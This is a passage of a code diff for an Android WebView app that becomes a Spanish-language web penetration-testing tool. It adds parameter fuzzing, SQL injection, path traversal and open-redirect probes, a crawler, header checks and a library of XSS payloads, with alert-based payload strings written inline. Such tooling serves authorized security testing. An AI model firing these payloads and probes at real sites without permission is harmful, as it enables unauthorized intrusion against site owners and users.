@@ -150,6 +150,30 @@ public class MainActivity extends Activity {
     private int scanVuln;
     private java.util.LinkedHashMap<String, String> coverageContexts = new java.util.LinkedHashMap<>();
     private String autofillResults;
+    // Reorganización v3.0: la app deja de ser un depurador genérico y pasa
+    // a ser una herramienta de pruebas de seguridad. Pestañas: Consola,
+    // Solicitudes, Repetidor, OWASP, JS, Recon, VPN y Reporte.
+    private java.util.HashSet<String> reconExpanded = new java.util.HashSet<>();
+    private String repeaterView = "rep";
+    // Intruso (v3.0).
+    private String intruderParam = "";
+    private String intruderList = "xss";
+    private String intruderCustom = "";
+    private boolean intruderRunning;
+    private java.util.ArrayList<String[]> intruderResults = new java.util.ArrayList<>();
+    private java.util.ArrayList<String> intruderFindings = new java.util.ArrayList<>();
+    private int intruderBaselineStatus = -1;
+    private int intruderBaselineLength = -1;
+    private String intruderStatus;
+    private String intruderLastBody;
+    // Mapa del sitio y tecnologías (v3.0, Recon).
+    private boolean crawlRunning;
+    private java.util.ArrayList<String[]> crawlResults = new java.util.ArrayList<>();
+    private String crawlStatus;
+    private String techResults;
+    private boolean techAnalyzing;
+    // Cabeceras de seguridad (v3.0).
+    private String securityHeadersResults;
     private String xssPayload = "<img src=x onerror=alert('XSS')>";
     private String xssTestResult;
     private String xssAlertText;
@@ -288,10 +312,9 @@ public class MainActivity extends Activity {
 
         webView = new WebView(this); root.addView(webView, new LinearLayout.LayoutParams(-1, 0, 1));
         LinearLayout tools = new LinearLayout(this); tools.setGravity(Gravity.CENTER_VERTICAL); tools.setPadding(dp(3), 0, dp(3), 0); tools.setBackgroundColor(Color.rgb(15,17,21));
-        addTool(tools, "CONSOLA", "Consola"); addTool(tools, "RED", "Solicitudes"); addTool(tools, "DETAIL", "Detalle"); addTool(tools, "BLOCK", "Bloqueo");
-        addTool(tools, "THROTTLE", "Red simulada"); addTool(tools, "CACHE", "Caché"); addTool(tools, "COOKIES", "Cookies"); addTool(tools, "SOCKETS", "Sockets");
-        addTool(tools, "SECURITY", "Seguridad"); addTool(tools, "EXPORT", "Exportar"); addTool(tools, "TIMELINE", "Timeline"); addTool(tools, "DOM", "DOM");
-        addTool(tools, "DATOS", "Datos"); addTool(tools, "CDP", "CDP"); addTool(tools, "PERF", "Rendimiento"); addTool(tools, "VPN", "VPN"); addTool(tools, "JS", "JS y bundles"); addTool(tools, "DNS", "DNS"); addTool(tools, "OWASP", "OWASP"); addTool(tools, "REPETIDOR", "Repetidor");
+        addTool(tools, "CONSOLA", "Consola"); addTool(tools, "RED", "Solicitudes"); addTool(tools, "REPETIDOR", "Repetidor");
+        addTool(tools, "OWASP", "OWASP"); addTool(tools, "JS", "JS y bundles"); addTool(tools, "RECON", "Recon");
+        addTool(tools, "VPN", "VPN"); addTool(tools, "REPORTE", "Reporte");
         HorizontalScrollView toolScroll = new HorizontalScrollView(this); toolScroll.setHorizontalScrollBarEnabled(false); toolScroll.addView(tools); root.addView(toolScroll, new LinearLayout.LayoutParams(-1, dp(42)));
 
         LinearLayout panel = new LinearLayout(this); panel.setOrientation(LinearLayout.VERTICAL); panel.setBackgroundColor(Color.rgb(15,17,21));
@@ -330,6 +353,9 @@ public class MainActivity extends Activity {
         dnsResults.clear();
         dnsExpanded.clear();
         dnsResolving = false;
+        crawlResults.clear();
+        crawlStatus = null;
+        techResults = null;
         xssTestResult = null;
         xssTestActive = false;
         clearCoverageState();
@@ -349,52 +375,21 @@ public class MainActivity extends Activity {
     private void renderPanel() {
         if (panelContent == null) return;
         panelContent.removeAllViews();
-        if (activePanel.equals("DOM")) {
-            addPanelText("Inspector DOM/CSS: toca un elemento de la página para examinarlo.", Color.LTGRAY);
-            Button inspect = button("Inspeccionar elemento tocado"); inspect.setOnClickListener(v -> inspectTouchedElement()); panelContent.addView(inspect);
-        } else if (activePanel.equals("DATOS")) {
-            addPanelText("Almacenamiento del dominio actual", Color.LTGRAY);
-            Button inspect = button("Ver localStorage y sessionStorage"); inspect.setOnClickListener(v -> inspectStorage()); panelContent.addView(inspect);
-            Button clear = button("Borrar almacenamiento y cookies de este sitio"); clear.setOnClickListener(v -> clearSiteData()); panelContent.addView(clear);
-        } else if (activePanel.equals("CDP")) {
-            addPanelText(BuildConfig.DEBUG ? "CDP disponible en modo debug: conecta Chrome DevTools para ver frames, scopes y breakpoints." : "CDP está desactivado en esta compilación de producción.", Color.LTGRAY);
-            Button instructions = button("Ver instrucciones de conexión CDP"); instructions.setOnClickListener(v -> showCdpInstructions()); panelContent.addView(instructions);
-        } else if (activePanel.equals("PERF")) {
-            showToolView("Rendimiento", "LISTO", "Métricas Navigation Timing de la página actual.", "Carga", "DOMContentLoaded", "Transferencia");
-            Button details = button("Ver métricas detalladas"); details.setOnClickListener(v -> showPerformance()); panelContent.addView(details);
-        } else if (activePanel.equals("VPN")) {
+        if (activePanel.equals("VPN")) {
             showVpnPanel();
         } else if (activePanel.equals("JS")) {
             showJsPanel();
-        } else if (activePanel.equals("DNS")) {
-            showDnsPanel();
         } else if (activePanel.equals("OWASP")) {
             showOwaspPanel();
         } else if (activePanel.equals("REPETIDOR")) {
             showRepeaterPanel();
+        } else if (activePanel.equals("RECON")) {
+            showReconPanel();
+        } else if (activePanel.equals("REPORTE")) {
+            showReportPanel();
         } else if (activePanel.equals("RED")) {
             showToolView("Solicitudes", BuildConfig.DEBUG ? "CAPTURANDO" : "LIMITADO", "Vista independiente de Network CDP: requestId, método, URL, status, tipo y timing.", "0 solicitudes", "0 errores", "0 B");
             renderCdpNetworkRecords();
-        } else if (activePanel.equals("DETAIL")) {
-            showToolView("Detalle de solicitud", "SELECCIONA", "Selecciona una solicitud para consultar headers, payload, response, timing e initiator.", "Headers", "Payload", "Response");
-        } else if (activePanel.equals("BLOCK")) {
-            showToolView("Bloqueo e interceptación", "INACTIVO", "Reglas aisladas de bloqueo, redirección, respuesta simulada y fallo controlado.", "0 reglas", "0 bloqueadas", "0 reemplazos");
-            Button rules = button("Administrar reglas"); rules.setOnClickListener(v -> showResult("Reglas de bloqueo", "Aún no hay reglas configuradas.")); panelContent.addView(rules);
-        } else if (activePanel.equals("THROTTLE")) {
-            showToolView("Simulación de red", "NORMAL", "Perfil independiente de latencia, subida, descarga y modo offline.", "Latencia: 0 ms", "Descarga: ilimitada", "Offline: no");
-        } else if (activePanel.equals("CACHE")) {
-            showToolView("Caché y Service Workers", "HABILITADA", "Controles aislados para caché, recarga limpia, IndexedDB y Service Workers.", "Cache: activa", "Service Workers: pendiente", "IndexedDB: pendiente");
-        } else if (activePanel.equals("COOKIES")) {
-            showToolView("Cookies y headers", "DOMINIO ACTUAL", "Vista protegida de cookies, atributos, headers temporales y datos sensibles ocultos.", "Cookies: pendiente", "Secure: pendiente", "HttpOnly: oculto");
-        } else if (activePanel.equals("SOCKETS")) {
-            showToolView("WebSockets y SSE", "SIN CONEXIONES", "Conexiones, frames, mensajes SSE, reconexiones y códigos de cierre.", "0 WebSockets", "0 frames", "0 SSE");
-        } else if (activePanel.equals("SECURITY")) {
-            showToolView("Seguridad TLS", "PENDIENTE CDP", "TLS, certificados, mixed content, HTTP bloqueado y redirecciones HTTPS.", "TLS: pendiente", "Certificado: pendiente", "Mixed content: pendiente");
-        } else if (activePanel.equals("EXPORT")) {
-            showToolView("Exportación", "LISTO", "Exporta datos sin mezclar fuentes: HAR, JSON, CSV, cURL o respuesta individual.", "HAR", "JSON", "cURL");
-            Button export = button("Preparar exportación"); export.setOnClickListener(v -> exportRecords()); panelContent.addView(export);
-        } else if (activePanel.equals("TIMELINE")) {
-            showToolView("Timeline de red", "SIN DATOS", "Vista temporal correlacionada por requestId, loaderId, frameId y timestamp.", "0 solicitudes", "0 ms", "0 B");
         } else {
             List<String> records = activePanel.equals("RED") ? networkRecords : consoleRecords;
             String query = filterInput.getText().toString().toLowerCase(Locale.ROOT);
@@ -476,17 +471,6 @@ public class MainActivity extends Activity {
         animation.setBackgroundColor(Color.TRANSPARENT);
         animation.playAnimation();
         return animation;
-    }
-
-    private void showCdpInstructions() {
-        String text = BuildConfig.DEBUG
-                ? "1. Instala este APK debug y conecta ADB.\n\n"
-                + "2. PID: adb shell pidof com.zapia.debugbrowser\n\n"
-                + "3. Socket: adb forward tcp:9222 localabstract:webview_devtools_remote_<PID>\n\n"
-                + "4. Abre chrome://inspect/#devices en Chrome.\n\n"
-                + "5. En Sources encontrarás callFrames, scopes, breakpoints, pausa, continuar y step-over/step-into."
-                : "Esta función solo está disponible en builds debug.";
-        showResult("Chrome DevTools Protocol", text);
     }
 
     // VPN y Zero Trust: BrowserDebug no incrusta su propio túnel VPN (eso
@@ -597,6 +581,8 @@ public class MainActivity extends Activity {
         });
         panelContent.addView(jsInput, new LinearLayout.LayoutParams(-1, dp(72)));
         addPanelButton("Ejecutar JS", v -> runJsExpression());
+        addPanelText("Inspeccionar elemento", Color.WHITE);
+        addPanelButton("Inspeccionar elemento tocado", v -> inspectTouchedElement());
 
         addPanelText("Bundles JavaScript", Color.WHITE);
         addPanelButton("Analizar bundles JS", v -> analyzeJsBundles());
@@ -612,6 +598,22 @@ public class MainActivity extends Activity {
             addPanelButton((i + 1) + " · " + jsPayloadLabels.get(i), v -> { xssPayload = value; xssTestContext = context; testXssPayload(); });
         }
         if (jsBundlesJson != null && jsPayloadValues.isEmpty()) addPanelText("Aún no se han generado payloads para estos bundles.", Color.LTGRAY);
+
+        addPanelText("Biblioteca de payloads", Color.WHITE);
+        addPanelText("127 payloads curados de tres repositorios públicos (theWeborion/xss-bypass-techniques, pgaijin66/XSS-Payloads y hakluke/weaponised-XSS-payloads). Toca una categoría y luego un payload para probarlo directamente. Los marcados (clic), (ratón) o (tecla) necesitan interacción, y los de exfiltración no disparan alert: solo sirven con un servidor de escucha propio.", Color.LTGRAY);
+        for (String cat : xssLibraryCategories()) {
+            final String c = cat;
+            addPanelButton((libraryCategory.equals(c) ? "● " : "") + c + " (" + xssLibraryByCategory(c).size() + ")", v -> { libraryCategory = c; renderNow(); });
+        }
+        for (String[] row : xssLibraryByCategory(libraryCategory)) {
+            final String value = row[2];
+            final String tag = row[1];
+            final String context = detectPayloadContext(value);
+            String label = value.length() > 80 ? value.substring(0, 80) + "…" : value;
+            if (!tag.isEmpty()) label += "  (" + tag + ")";
+            final String fLabel = label;
+            addPanelButton(fLabel, v -> { xssPayload = value; xssTestContext = context; testXssPayload(); });
+        }
 
         addPanelText("Sumideros en el contenido", Color.WHITE);
         addPanelText("Descarga el código de los bundles (máx. 5, hasta 200 KB cada uno) y busca sumideros peligrosos: innerHTML, document.write, eval, Function, insertAdjacentHTML, .html() y más. Los sumideros encontrados generan payloads en la lista de arriba.", Color.LTGRAY);
@@ -1622,6 +1624,7 @@ public class MainActivity extends Activity {
         new Thread(() -> {
             String csp = null;
             String cspReportOnly = null;
+            String hsts = null, xfo = null, xcto = null, referrer = null, permissions = null, server = null, poweredBy = null;
             java.util.ArrayList<String> setCookies = new java.util.ArrayList<>();
             String error = null;
             java.net.HttpURLConnection conn = null;
@@ -1635,11 +1638,18 @@ public class MainActivity extends Activity {
                 java.util.Map<String, java.util.List<String>> headers = conn.getHeaderFields();
                 if (headers != null) {
                     for (java.util.Map.Entry<String, java.util.List<String>> e : headers.entrySet()) {
-                        if (e.getKey() == null) continue;
+                        if (e.getKey() == null || e.getValue().isEmpty()) continue;
                         String k = e.getKey().toLowerCase(java.util.Locale.ROOT);
-                        if (k.equals("content-security-policy") && !e.getValue().isEmpty()) csp = e.getValue().get(0);
-                        else if (k.equals("content-security-policy-report-only") && !e.getValue().isEmpty()) cspReportOnly = e.getValue().get(0);
+                        if (k.equals("content-security-policy")) csp = e.getValue().get(0);
+                        else if (k.equals("content-security-policy-report-only")) cspReportOnly = e.getValue().get(0);
                         else if (k.equals("set-cookie")) setCookies.addAll(e.getValue());
+                        else if (k.equals("strict-transport-security")) hsts = e.getValue().get(0);
+                        else if (k.equals("x-frame-options")) xfo = e.getValue().get(0);
+                        else if (k.equals("x-content-type-options")) xcto = e.getValue().get(0);
+                        else if (k.equals("referrer-policy")) referrer = e.getValue().get(0);
+                        else if (k.equals("permissions-policy")) permissions = e.getValue().get(0);
+                        else if (k.equals("server")) server = e.getValue().get(0);
+                        else if (k.equals("x-powered-by")) poweredBy = e.getValue().get(0);
                     }
                 }
                 try { java.io.InputStream in = conn.getInputStream(); byte[] b = new byte[4096]; while (in.read(b) != -1) { } in.close(); } catch (Exception ignored) { }
@@ -1652,18 +1662,36 @@ public class MainActivity extends Activity {
             final String cspRoFinal = cspReportOnly;
             final java.util.ArrayList<String> cookiesFinal = setCookies;
             final String errorFinal = error;
+            final String securityFinal = buildSecurityHeadersResult(hsts, xfo, xcto, referrer, permissions, server, poweredBy, error);
             runOnUiThread(() -> {
                 cspAnalyzing = false;
                 cspResults = buildCspResult(cspFinal, cspRoFinal, errorFinal);
                 cookieResults = buildCookieResult(cookiesFinal, errorFinal);
+                securityHeadersResults = securityFinal;
                 if (scanRunning) {
                     if (cspResults != null && (cspResults.contains("Sin CSP") || cspResults.contains("unsafe-inline") || cspResults.contains("unsafe-eval"))) addScanFinding("[MEDIO] CSP débil o ausente (ver sección CSP)");
                     if (cookieResults != null && cookieResults.contains("HttpOnly: NO")) addScanFinding("[MEDIO] Hay cookies sin HttpOnly (ver sección Cookies)");
+                    if (securityFinal != null && securityFinal.contains("Strict-Transport-Security: ausente")) addScanFinding("[MEDIO] Falta Strict-Transport-Security");
+                    if (securityFinal != null && securityFinal.contains("X-Frame-Options: ausente")) addScanFinding("[MEDIO] Falta X-Frame-Options (clickjacking)");
+                    if (securityFinal != null && securityFinal.contains("X-Content-Type-Options: ausente")) addScanFinding("[MEDIO] Falta X-Content-Type-Options");
                     advanceScanForStep(scanCurrentId);
                 }
                 if (activePanel.equals("OWASP")) renderNow();
             });
         }).start();
+    }
+
+    private String buildSecurityHeadersResult(String hsts, String xfo, String xcto, String referrer, String permissions, String server, String poweredBy, String error) {
+        if (error != null) return "No se pudieron leer las cabeceras: " + error;
+        StringBuilder out = new StringBuilder("Cabeceras de seguridad:\n");
+        out.append("• Strict-Transport-Security: ").append(hsts == null ? "ausente" : hsts).append("\n");
+        out.append("• X-Frame-Options: ").append(xfo == null ? "ausente" : xfo).append("\n");
+        out.append("• X-Content-Type-Options: ").append(xcto == null ? "ausente" : xcto).append("\n");
+        out.append("• Referrer-Policy: ").append(referrer == null ? "ausente" : referrer).append("\n");
+        out.append("• Permissions-Policy: ").append(permissions == null ? "ausente" : permissions).append("\n");
+        out.append("• Server: ").append(server == null ? "no declarado" : server).append("\n");
+        out.append("• X-Powered-By: ").append(poweredBy == null ? "no declarado" : poweredBy);
+        return out.toString();
     }
 
     private String buildCspResult(String csp, String cspReportOnly, String error) {
@@ -1761,6 +1789,9 @@ public class MainActivity extends Activity {
     private void showRepeaterPanel() {
         addPanelText("Repetidor · estilo Burp", Color.rgb(105, 205, 255));
         addPanelText("Edita una petición y reenvíala. Sale directa desde el teléfono, con las cookies de la sesión del WebView y su User-Agent, salvo que los cambies en las cabeceras.", Color.LTGRAY);
+        addPanelButton(repeaterView.equals("rep") ? "● Repetidor" : "Repetidor", v -> { repeaterView = "rep"; renderNow(); });
+        addPanelButton(repeaterView.equals("int") ? "● Intruso" : "Intruso", v -> { repeaterView = "int"; renderNow(); });
+        if (repeaterView.equals("int")) { showIntruderPanel(); return; }
         LinearLayout row = new LinearLayout(this);
         row.setOrientation(LinearLayout.HORIZONTAL);
         EditText methodInput = new EditText(this);
@@ -2111,6 +2142,9 @@ public class MainActivity extends Activity {
             if (step.equals("probe")) { armScanWatchdog(); sendProbeViaUrl(); if (activePanel.equals("OWASP")) renderNow(); return; }
             if (step.equals("headers")) { armScanWatchdog(); analyzeHeaders(); if (activePanel.equals("OWASP")) renderNow(); return; }
             if (step.equals("waf")) { armScanWatchdog(); testWaf(); if (activePanel.equals("OWASP")) renderNow(); return; }
+            if (step.equals("sqli")) { armScanWatchdog(); runScanProbes("sqli"); if (activePanel.equals("OWASP")) renderNow(); return; }
+            if (step.equals("traversal")) { armScanWatchdog(); runScanProbes("traversal"); if (activePanel.equals("OWASP")) renderNow(); return; }
+            if (step.equals("redirect")) { armScanWatchdog(); runScanProbes("redirect"); if (activePanel.equals("OWASP")) renderNow(); return; }
             if (step.startsWith("canary:")) { armScanWatchdog(); testEntryPoint(step.substring(7)); if (activePanel.equals("OWASP")) renderNow(); return; }
             if (step.startsWith("payload:")) { armScanWatchdog(); sendScanPayload(step.substring(8)); if (activePanel.equals("OWASP")) renderNow(); return; }
         }
@@ -2123,6 +2157,9 @@ public class MainActivity extends Activity {
         if (step.equals("probe")) return "sondeando caracteres críticos";
         if (step.equals("headers")) return "analizando CSP y cookies";
         if (step.equals("waf")) return "probando WAF";
+        if (step.equals("sqli")) return "probando inyección SQL";
+        if (step.equals("traversal")) return "probando path traversal";
+        if (step.equals("redirect")) return "probando redirección abierta";
         if (step.startsWith("canary:")) return "enviando canario a " + step.substring(7);
         if (step.startsWith("payload:")) return "probando payload en " + step.substring(8);
         return step;
@@ -2158,6 +2195,9 @@ public class MainActivity extends Activity {
         scanSteps.add("probe");
         scanSteps.add("headers");
         scanSteps.add("waf");
+        scanSteps.add("sqli");
+        scanSteps.add("traversal");
+        scanSteps.add("redirect");
     }
 
     private void buildScanPayloadSteps() {
@@ -2172,8 +2212,8 @@ public class MainActivity extends Activity {
     }
 
     private String payloadForContext(String ctx) {
-        if ("atributo".equals(ctx)) return "javascript:alert(document.domain)";
-        if ("script".equals(ctx)) return "';alert(document.domain);//";
+        if ("atributo".equals(ctx)) return firstLibraryPayload("Contexto atributo");
+        if ("script".equals(ctx)) return firstLibraryPayload("Contexto script / CSS");
         if ("css".equals(ctx)) return "</style><script>alert(document.domain)</script>";
         return "<img src=x onerror=alert(document.domain)>";
     }
@@ -2247,7 +2287,8 @@ public class MainActivity extends Activity {
         StringBuilder out = new StringBuilder();
         out.append("Escaneo terminado. Puntos probados: ").append(coverageTested.size())
            .append("  •  Reflejados: ").append(scanReflected)
-           .append("  •  Con ejecución XSS: ").append(scanVuln).append("\n");
+           .append("  •  Con ejecución XSS: ").append(scanVuln)
+           .append("  •  Hallazgos: ").append(scanFindings.size()).append("\n");
         if (scanFindings.isEmpty()) out.append("Sin hallazgos de ejecución. Los puntos reflejados están en Cobertura para probar otros payloads a mano.");
         scanStatus = out.toString();
         if (activePanel.equals("OWASP")) renderNow();
@@ -2434,6 +2475,753 @@ public class MainActivity extends Activity {
         renderNow();
     }
 
+    // Recon, Reporte, Intruso y sondas ampliadas del escaneo (v3.0).
+    // Recon agrupa DNS, mapa del sitio, tecnologías y almacenamiento del
+    // sitio; Reporte reúne los hallazgos del escaneo y del Intruso. El
+    // Intruso ataca un parámetro de la URL del Repetidor con una lista de
+    // payloads y compara cada respuesta con la original. Las sondas del
+    // escaneo prueban SQLi, path traversal y redirección abierta con
+    // peticiones directas y buscan firmas de error en el cuerpo.
+    private void reconSection(String key, String title) {
+        addPanelButton((reconExpanded.contains(key) ? "▼ " : "▶ ") + title, v -> {
+            if (reconExpanded.contains(key)) reconExpanded.remove(key); else reconExpanded.add(key);
+            renderNow();
+        });
+    }
+
+    private void showReconPanel() {
+        addPanelText("Recon · reconocimiento del sitio", Color.rgb(105, 205, 255));
+        addPanelText("DNS, mapa del sitio, tecnologías y almacenamiento. Toca cada sección para desplegarla.", Color.LTGRAY);
+        reconSection("DNS", "DNS · dominio y hosts");
+        if (reconExpanded.contains("DNS")) showDnsPanel();
+        reconSection("MAPA", "Mapa del sitio · rastreador");
+        if (reconExpanded.contains("MAPA")) showCrawlSection();
+        reconSection("TEC", "Tecnologías · servidor y stack");
+        if (reconExpanded.contains("TEC")) showTechSection();
+        reconSection("DATOS", "Almacenamiento del sitio");
+        if (reconExpanded.contains("DATOS")) {
+            addPanelText("Almacenamiento del dominio actual", Color.LTGRAY);
+            addPanelButton("Ver localStorage y sessionStorage", v -> inspectStorage());
+            addPanelButton("Borrar almacenamiento y cookies de este sitio", v -> clearSiteData());
+        }
+    }
+
+    private void showCrawlSection() {
+        addPanelText("Recorre los enlaces del mismo dominio (profundidad 2, máx. 30 URLs) y lista cada URL con su estado. Toca una URL para abrirla en el navegador y probarla.", Color.LTGRAY);
+        addPanelButton(crawlRunning ? "Detener rastreo" : "Explorar sitio", v -> { if (crawlRunning) crawlRunning = false; else crawlSite(); });
+        if (crawlStatus != null) addPanelText(crawlStatus, Color.WHITE);
+        if (!crawlResults.isEmpty()) {
+            for (String[] row : crawlResults) {
+                final String url = row[0];
+                addPanelButton(row[1] + "  " + shortUrl(url), v -> navigate(url));
+            }
+        }
+    }
+
+    private void crawlSite() {
+        String start = webView.getUrl();
+        if (start == null) { Toast.makeText(this, "Carga una página primero", Toast.LENGTH_SHORT).show(); return; }
+        crawlRunning = true;
+        crawlResults.clear();
+        crawlStatus = "Rastreando " + shortUrl(start) + "…";
+        renderNow();
+        final String startUrl = start;
+        new Thread(() -> {
+            java.util.LinkedHashSet<String> visited = new java.util.LinkedHashSet<>();
+            java.util.ArrayDeque<String[]> queue = new java.util.ArrayDeque<>();
+            queue.add(new String[]{startUrl, "0"});
+            String host;
+            try { host = new java.net.URL(startUrl).getHost(); } catch (Exception e) { host = ""; }
+            final String fHost = host;
+            while (crawlRunning && !queue.isEmpty() && visited.size() < 30) {
+                String[] item = queue.poll();
+                String url = item[0];
+                int depth = Integer.parseInt(item[1]);
+                if (visited.contains(url)) continue;
+                visited.add(url);
+                int code = -1;
+                String body = "";
+                java.net.HttpURLConnection conn = null;
+                try {
+                    conn = (java.net.HttpURLConnection) new java.net.URL(url).openConnection();
+                    conn.setConnectTimeout(6000);
+                    conn.setReadTimeout(8000);
+                    conn.setRequestProperty("User-Agent", webView.getSettings().getUserAgentString());
+                    conn.setInstanceFollowRedirects(true);
+                    code = conn.getResponseCode();
+                    java.io.InputStream in;
+                    try { in = conn.getInputStream(); } catch (Exception e) { in = conn.getErrorStream(); }
+                    if (in != null) {
+                        java.io.ByteArrayOutputStream buf = new java.io.ByteArrayOutputStream();
+                        byte[] chunk = new byte[8192];
+                        int read, total = 0;
+                        while ((read = in.read(chunk)) != -1 && total < 256 * 1024) { buf.write(chunk, 0, read); total += read; }
+                        in.close();
+                        body = new String(buf.toByteArray(), java.nio.charset.StandardCharsets.UTF_8);
+                    }
+                } catch (Exception ignored) { } finally { if (conn != null) conn.disconnect(); }
+                final int fCode = code;
+                final String fUrl = url;
+                runOnUiThread(() -> {
+                    crawlResults.add(new String[]{fUrl, fCode < 0 ? "sin respuesta" : ("HTTP " + fCode)});
+                    crawlStatus = "Rastreadas " + crawlResults.size() + " URLs…";
+                    if (activePanel.equals("RECON")) renderNow();
+                });
+                if (depth < 2 && code == 200 && !body.isEmpty()) {
+                    java.util.regex.Matcher m = java.util.regex.Pattern.compile("(?:href|action)\\s*=\\s*[\"']([^\"'#>]+)[\"']").matcher(body);
+                    while (m.find() && queue.size() < 60) {
+                        try {
+                            java.net.URL abs = new java.net.URL(new java.net.URL(url), m.group(1));
+                            if (!"http".equals(abs.getProtocol()) && !"https".equals(abs.getProtocol())) continue;
+                            if (!host.equals(abs.getHost())) continue;
+                            String clean = abs.toString().split("#")[0];
+                            if (!visited.contains(clean)) queue.add(new String[]{clean, String.valueOf(depth + 1)});
+                        } catch (Exception ignored) { }
+                    }
+                }
+                try { Thread.sleep(400); } catch (InterruptedException ignored) { }
+            }
+            crawlRunning = false;
+            runOnUiThread(() -> {
+                crawlStatus = "Rastreo terminado: " + crawlResults.size() + " URLs del dominio " + fHost + ".";
+                if (activePanel.equals("RECON")) renderNow();
+            });
+        }).start();
+    }
+
+    private void showTechSection() {
+        addPanelText("Detecta el servidor, el framework y las librerías por las cabeceras y el HTML de la página actual.", Color.LTGRAY);
+        addPanelButton(techAnalyzing ? "Analizando…" : "Detectar tecnologías", v -> detectTech());
+        if (techResults != null) addPanelText(techResults, Color.rgb(215, 220, 230));
+    }
+
+    private void detectTech() {
+        String url = webView.getUrl();
+        if (url == null) { Toast.makeText(this, "Carga una página primero", Toast.LENGTH_SHORT).show(); return; }
+        if (techAnalyzing) return;
+        techAnalyzing = true;
+        techResults = "Analizando " + shortUrl(url) + "…";
+        renderNow();
+        final String target = url;
+        new Thread(() -> {
+            String server = null, poweredBy = null, generator = null;
+            java.util.ArrayList<String> libs = new java.util.ArrayList<>();
+            String error = null;
+            java.net.HttpURLConnection conn = null;
+            try {
+                conn = (java.net.HttpURLConnection) new java.net.URL(target).openConnection();
+                conn.setConnectTimeout(8000);
+                conn.setReadTimeout(10000);
+                conn.setRequestProperty("User-Agent", webView.getSettings().getUserAgentString());
+                conn.setInstanceFollowRedirects(true);
+                conn.connect();
+                java.util.Map<String, java.util.List<String>> headers = conn.getHeaderFields();
+                if (headers != null) {
+                    for (java.util.Map.Entry<String, java.util.List<String>> e : headers.entrySet()) {
+                        if (e.getKey() == null || e.getValue().isEmpty()) continue;
+                        String k = e.getKey().toLowerCase(java.util.Locale.ROOT);
+                        if (k.equals("server")) server = e.getValue().get(0);
+                        else if (k.equals("x-powered-by")) poweredBy = e.getValue().get(0);
+                    }
+                }
+                java.io.InputStream in;
+                try { in = conn.getInputStream(); } catch (Exception e) { in = conn.getErrorStream(); }
+                String body = "";
+                if (in != null) {
+                    java.io.ByteArrayOutputStream buf = new java.io.ByteArrayOutputStream();
+                    byte[] chunk = new byte[8192];
+                    int read, total = 0;
+                    while ((read = in.read(chunk)) != -1 && total < 256 * 1024) { buf.write(chunk, 0, read); total += read; }
+                    in.close();
+                    body = new String(buf.toByteArray(), java.nio.charset.StandardCharsets.UTF_8);
+                }
+                java.util.regex.Matcher gm = java.util.regex.Pattern.compile("<meta[^>]+name=[\"']generator[\"'][^>]+content=[\"']([^\"']+)[\"']", java.util.regex.Pattern.CASE_INSENSITIVE).matcher(body);
+                if (gm.find()) generator = gm.group(1);
+                String lower = body.toLowerCase(java.util.Locale.ROOT);
+                if (lower.contains("wp-content") || lower.contains("wp-includes")) libs.add("WordPress");
+                if (lower.contains("drupal")) libs.add("Drupal");
+                if (lower.contains("joomla")) libs.add("Joomla");
+                if (lower.contains("jquery")) libs.add("jQuery");
+                if (lower.contains("angular")) libs.add("Angular");
+                if (lower.contains("vue")) libs.add("Vue");
+                if (lower.contains("react")) libs.add("React");
+                if (lower.contains("bootstrap")) libs.add("Bootstrap");
+                if (lower.contains("laravel")) libs.add("Laravel");
+            } catch (Exception e) {
+                error = e.getMessage();
+            } finally {
+                if (conn != null) conn.disconnect();
+            }
+            final String fServer = server, fPowered = poweredBy, fGen = generator, fError = error;
+            final java.util.ArrayList<String> fLibs = libs;
+            runOnUiThread(() -> {
+                techAnalyzing = false;
+                if (fError != null) techResults = "No se pudo analizar: " + fError;
+                else {
+                    StringBuilder out = new StringBuilder("Tecnologías detectadas en " + shortUrl(target) + ":\n");
+                    out.append("• Servidor: ").append(fServer == null ? "no declarado" : fServer).append("\n");
+                    out.append("• X-Powered-By: ").append(fPowered == null ? "no declarado" : fPowered).append("\n");
+                    out.append("• Generador: ").append(fGen == null ? "no declarado" : fGen).append("\n");
+                    out.append("• Librerías/CMS: ").append(fLibs.isEmpty() ? "ninguna detectada" : String.join(", ", fLibs));
+                    techResults = out.toString();
+                }
+                if (activePanel.equals("RECON")) renderNow();
+            });
+        }).start();
+    }
+
+    private void showReportPanel() {
+        addPanelText("Reporte · hallazgos", Color.rgb(105, 205, 255));
+        addPanelText("Todo lo que encontraron el escaneo automático y el Intruso, en un solo lugar, listo para copiar o compartir.", Color.LTGRAY);
+        int total = scanFindings.size() + intruderFindings.size();
+        addPanelText("Hallazgos: " + total + "  •  del escaneo: " + scanFindings.size() + "  •  del Intruso: " + intruderFindings.size(), Color.WHITE);
+        if (total == 0) addPanelText("Aún no hay hallazgos. Ejecuta el escaneo automático en OWASP o un ataque en el Intruso.", Color.LTGRAY);
+        else {
+            StringBuilder out = new StringBuilder();
+            if (!scanFindings.isEmpty()) {
+                out.append("Del escaneo:\n");
+                for (String f : scanFindings) out.append("• ").append(f).append("\n");
+            }
+            if (!intruderFindings.isEmpty()) {
+                if (out.length() > 0) out.append("\n");
+                out.append("Del Intruso:\n");
+                for (String f : intruderFindings) out.append("• ").append(f).append("\n");
+            }
+            addPanelText(out.toString(), Color.rgb(215, 220, 230));
+        }
+        addPanelButton("Copiar reporte", v -> {
+            String text = buildReportText();
+            ClipboardManager cm = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
+            cm.setPrimaryClip(ClipData.newPlainText("Reporte BrowserDebug", text));
+            Toast.makeText(this, "Reporte copiado", Toast.LENGTH_SHORT).show();
+        });
+        addPanelButton("Compartir reporte", v -> {
+            Intent intent = new Intent(Intent.ACTION_SEND);
+            intent.setType("text/plain");
+            intent.putExtra(Intent.EXTRA_SUBJECT, "Reporte BrowserDebug");
+            intent.putExtra(Intent.EXTRA_TEXT, buildReportText());
+            startActivity(Intent.createChooser(intent, "Compartir reporte"));
+        });
+        addPanelButton("Exportar registros (consola/red)", v -> exportRecords());
+        addPanelButton("Limpiar hallazgos", v -> { scanFindings.clear(); intruderFindings.clear(); renderNow(); });
+    }
+
+    private String buildReportText() {
+        StringBuilder out = new StringBuilder();
+        out.append("BrowserDebug · reporte de hallazgos\n");
+        out.append("URL: ").append(webView.getUrl() == null ? "sin página" : webView.getUrl()).append("\n");
+        out.append("Fecha: ").append(new java.text.SimpleDateFormat("yyyy-MM-dd HH:mm", java.util.Locale.US).format(new java.util.Date())).append("\n\n");
+        if (scanFindings.isEmpty() && intruderFindings.isEmpty()) out.append("Sin hallazgos.\n");
+        if (!scanFindings.isEmpty()) {
+            out.append("Del escaneo automático:\n");
